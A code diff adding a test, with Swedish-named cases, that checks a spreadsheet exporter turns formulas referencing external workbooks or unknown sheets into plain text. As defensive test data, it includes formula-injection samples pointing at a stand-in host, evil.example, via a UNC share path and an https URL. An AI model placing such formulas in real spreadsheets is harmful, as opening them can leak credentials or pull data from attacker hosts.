@@ -168,3 +168,25 @@ test('förhandsbilden visar uträknade värden och ryms i kortet', () => {
   assert.ok(!svg.includes('=SUM'));
   assert.ok(svg.length < 24_000);
 });
+
+test('Excel-filen: referenser till andra arbetsböcker och okända blad blir text', async () => {
+  const res = ops(workbook(), [
+    {
+      op: 'set_cells',
+      cells: {
+        E2: "=1+'\\\\evil.example\\share\\[x.xlsx]S'!A1",
+        E3: "=SUM('[1]S'!A1:A3)",
+        E4: "='https://evil.example/[x.xlsx]S'!A1",
+        E5: '=Saknas!A1',
+        E6: '=Bolag!B2*2'
+      }
+    }
+  ]);
+  const wb = new ExcelJS.Workbook();
+  await wb.xlsx.load((await renderXlsx(res.spec)) as unknown as ArrayBuffer);
+  const ws = wb.getWorksheet('Bolag')!;
+  for (const ref of ['E2', 'E3', 'E4', 'E5']) {
+    assert.equal(typeof ws.getCell(ref).value, 'string', ref);
+  }
+  assert.equal((ws.getCell('E6').value as ExcelJS.CellFormulaValue).formula, 'Bolag!B2*2');
+});
